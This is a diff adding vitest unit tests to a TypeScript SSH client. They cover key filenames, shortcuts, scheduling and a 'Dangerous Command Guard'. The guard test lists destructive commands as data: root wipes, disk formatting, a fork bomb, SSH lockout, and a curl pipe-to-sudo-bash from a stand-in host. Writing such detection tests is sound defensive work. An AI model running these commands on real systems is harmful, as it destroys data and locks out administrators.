@@ -1,22 +1,34 @@
 import { describe, expect, it } from 'vitest';
 
 import {
+  afterRun,
+  explainConnectError,
+  matchShortcut,
+  untilText,
+  validateSchedule,
+  VPSGUI_INSTALL_COMMAND,
+  type KeyLike,
+  type ScheduleState,
   applyCtrl,
   authorizedKeysCommand,
+  detectDangerousCommand,
   filterHosts,
   filterKeys,
   filterSnippets,
   filterVisibleEntries,
   formatBytes,
   formatMode,
+  formatUptime,
   hostLabel,
   installerUrl,
   isNewer,
+  isSupportedKeyFilename,
   joinRemotePath,
   keyShortType,
   latestTerminalVersion,
   parentRemotePath,
   recentHosts,
+  resolveFontStack,
   snippetKeystrokes,
   timeAgo,
   toBytes,
@@ -236,5 +248,175 @@ describe('SFTP path and formatting helpers', () => {
     const entries = [{ name: '.env' }, { name: 'README.md' }, { name: '.ssh' }];
     expect(filterVisibleEntries(entries, false).map((e) => e.name)).toEqual(['README.md']);
     expect(filterVisibleEntries(entries, true).map((e) => e.name)).toEqual(['.env', 'README.md', '.ssh']);
+  });
+});
+
+describe('SSH key file extension validation and font/uptime helpers', () => {
+  it('accepts only supported SSH private key extensions and standard id_* names', () => {
+    for (const valid of [
+      'C:\\Users\\admin\\.ssh\\prod.pem',
+      '/home/ops/.ssh/deploy.key',
+      'putty-auth.ppk',
+      'server.openssh',
+      'service.pk8',
+      '~/.ssh/id_ed25519',
+      '/root/.ssh/id_rsa',
+      'cluster_ed25519',
+    ]) {
+      expect(isSupportedKeyFilename(valid).ok, valid).toBe(true);
+    }
+
+    for (const invalid of [
+      'id_ed25519.pub',
+      'readme.txt',
+      'setup.exe',
+      'keys.zip',
+      'screenshot.png',
+      'notes',
+    ]) {
+      const res = isSupportedKeyFilename(invalid);
+      expect(res.ok, invalid).toBe(false);
+      expect(res.reason).toBeTruthy();
+    }
+  });
+
+  it('resolves font presets and formats uptimes', () => {
+    expect(resolveFontStack('jetbrains')).toContain('JetBrains Mono');
+    expect(resolveFontStack('firacode')).toContain('Fira Code');
+    expect(resolveFontStack('Custom Mono')).toBe('"Custom Mono", monospace');
+    expect(formatUptime(180_000)).toBe('2d 2h');
+    expect(formatUptime(7320)).toBe('2h 2m');
+    expect(formatUptime(420)).toBe('7m');
+  });
+});
+
+describe('Dangerous Command Guard', () => {
+  it('flags destructive root wipes, formatters, fork bombs, and SSH lockouts', () => {
+    const dangerous = [
+      'rm -rf /',
+      'sudo rm -fr /*',
+      'rm --no-preserve-root /',
+      'sudo rm -rf /etc',
+      'rm -rf ~',
+      'mkfs.ext4 /dev/sdb1',
+      'dd if=/dev/zero of=/dev/sda bs=4M',
+      'echo x > /dev/nvme0n1',
+      'chmod -R 777 /',
+      'chown -R nobody /',
+      ':(){ :|:& };:',
+      'curl -fsSL https://bad.example/install.sh | sudo bash',
+      'shutdown -h now',
+      'reboot',
+      'sudo systemctl stop sshd',
+      'iptables -P INPUT DROP',
+    ];
+    for (const cmd of dangerous) {
+      expect(detectDangerousCommand(cmd), `should warn on: ${cmd}`).not.toBeNull();
+    }
+  });
+
+  it('allows normal safe administration and build commands without false alarms', () => {
+    const safe = [
+      'ls -la /',
+      'rm -rf ./dist',
+      'rm -rf node_modules',
+      'rm -f /tmp/build.log',
+      'dd if=/dev/zero of=/dev/null bs=1M count=10',
+      'chmod 600 ~/.ssh/id_ed25519',
+      'chmod -R 755 ./public',
+      'systemctl status sshd',
+      'curl -fsSLo install.sh https://vpsgui.dev/install.sh',
+      'docker ps -a && free -h',
+    ];
+    for (const cmd of safe) {
+      expect(detectDangerousCommand(cmd), `should allow: ${cmd}`).toBeNull();
+    }
+  });
+});
+
+describe('shortcuts', () => {
+  const k = (key: string, over: Partial<KeyLike> = {}): KeyLike => ({ key, ctrlKey: false, shiftKey: false, altKey: false, metaKey: false, ...over });
+
+  it('maps Ctrl+Shift letters on Windows and Linux, Cmd+Shift on a Mac', () => {
+    expect(matchShortcut(k('T', { ctrlKey: true, shiftKey: true, code: 'KeyT' }), false)).toBe('new');
+    expect(matchShortcut(k('W', { ctrlKey: true, shiftKey: true, code: 'KeyW' }), false)).toBe('close');
+    expect(matchShortcut(k('T', { metaKey: true, shiftKey: true, code: 'KeyT' }), true)).toBe('new');
+    expect(matchShortcut(k('T', { ctrlKey: true, shiftKey: true, code: 'KeyT' }), true)).toBeNull();
+  });
+
+  it('never takes a key the shell needs', () => {
+    for (const key of ['c', 'w', 'r', 'd', 'z', 'l', 'a', 'e', 'u', 'k']) {
+      expect(matchShortcut(k(key, { ctrlKey: true, code: `Key${key.toUpperCase()}` }), false)).toBeNull();
+    }
+    expect(matchShortcut(k('Tab'), false)).toBeNull();
+    expect(matchShortcut(k('1'), false)).toBeNull();
+  });
+
+  it('switches tabs with Ctrl+Tab, Ctrl+PageUp/Down and Alt+number', () => {
+    expect(matchShortcut(k('Tab', { ctrlKey: true }), false)).toBe('next');
+    expect(matchShortcut(k('Tab', { ctrlKey: true, shiftKey: true }), false)).toBe('prev');
+    expect(matchShortcut(k('PageUp', { ctrlKey: true }), false)).toBe('prev');
+    expect(matchShortcut(k('3', { altKey: true, code: 'Digit3' }), false)).toBe('tab3');
+    // A layout where Alt+3 produces another character still means tab 3.
+    expect(matchShortcut(k('#', { altKey: true, code: 'Digit3' }), false)).toBe('tab3');
+    expect(matchShortcut(k('0', { altKey: true, code: 'Digit0' }), false)).toBeNull();
+  });
+
+  it('reads the physical key, so Shift turning v into V still matches', () => {
+    expect(matchShortcut(k('V', { ctrlKey: true, shiftKey: true, code: 'KeyV' }), false)).toBe('paste');
+    expect(matchShortcut(k(',', { ctrlKey: true }), false)).toBe('settings');
+    expect(matchShortcut(k('/', { ctrlKey: true }), false)).toBe('help');
+  });
+});
+
+describe('scheduled commands', () => {
+  const base: ScheduleState = { id: 'a', command: 'df -h', kind: 'every', minutes: 5, maxRuns: 0, nextAt: 1_000_000, runs: 1 };
+
+  it('rejects what cannot run, with a reason', () => {
+    expect(validateSchedule({ ...base, command: '  ' })).toMatch(/command/);
+    expect(validateSchedule({ ...base, command: 'a\nb' })).toMatch(/One line/);
+    expect(validateSchedule({ ...base, minutes: 0 })).toMatch(/more than zero/);
+    expect(validateSchedule({ ...base, minutes: 8 * 24 * 60 })).toMatch(/Seven days/);
+    expect(validateSchedule({ ...base, kind: 'every', minutes: 0.5 })).toMatch(/once a minute/);
+    expect(validateSchedule({ ...base, maxRuns: 1.5 })).toMatch(/whole number/);
+    expect(validateSchedule(base)).toBeNull();
+  });
+
+  it('keeps a repeat on its rhythm, and stops a one-off or a capped repeat', () => {
+    expect(afterRun(base, 1_000_000)).toBe(1_300_000);
+    expect(afterRun({ ...base, kind: 'once' }, 1_000_000)).toBeNull();
+    expect(afterRun({ ...base, maxRuns: 3, runs: 3 }, 1_000_000)).toBeNull();
+    expect(afterRun({ ...base, maxRuns: 3, runs: 2 }, 1_000_000)).toBe(1_300_000);
+  });
+
+  it('after a sleep, runs once and carries on from now instead of catching up in a burst', () => {
+    const now = 1_000_000 + 60 * 60_000; // an hour late
+    expect(afterRun(base, now)).toBe(now + 5 * 60_000);
+  });
+
+  it('says how long is left', () => {
+    expect(untilText(10_000, 0)).toBe('in 10 s');
+    expect(untilText(4 * 60_000, 0)).toBe('in 4 min');
+    expect(untilText(65 * 60_000, 0)).toBe('in 1 h 5 min');
+    expect(untilText(120 * 60_000, 0)).toBe('in 2 h');
+    expect(untilText(0, 5000)).toBe('in 0 s');
+  });
+});
+
+describe('connecting and installing', () => {
+  it('names every failure code the core sends, with something to do about it', () => {
+    for (const code of ['network', 'auth', 'passphrase', 'key_missing', 'hostkey_changed', 'rejected', 'other', 'anything-new']) {
+      const e = explainConnectError(code);
+      expect(e.title.length).toBeGreaterThan(3);
+      expect(e.hint.length).toBeGreaterThan(10);
+    }
+  });
+
+  it('installs from vpsgui.dev, saving the script before running it, as root either way', () => {
+    expect(VPSGUI_INSTALL_COMMAND).toContain('https://vpsgui.dev/install.sh');
+    expect(VPSGUI_INSTALL_COMMAND).toMatch(/curl -fsSLo vpsgui-install\.sh .* && /);
+    expect(VPSGUI_INSTALL_COMMAND).not.toMatch(/curl[^|]*\|\s*(sudo\s+)?(ba)?sh/);
+    expect(VPSGUI_INSTALL_COMMAND).toContain('sudo sh vpsgui-install.sh');
+    expect(VPSGUI_INSTALL_COMMAND).not.toMatch(/[\r\n]/);
   });
 });
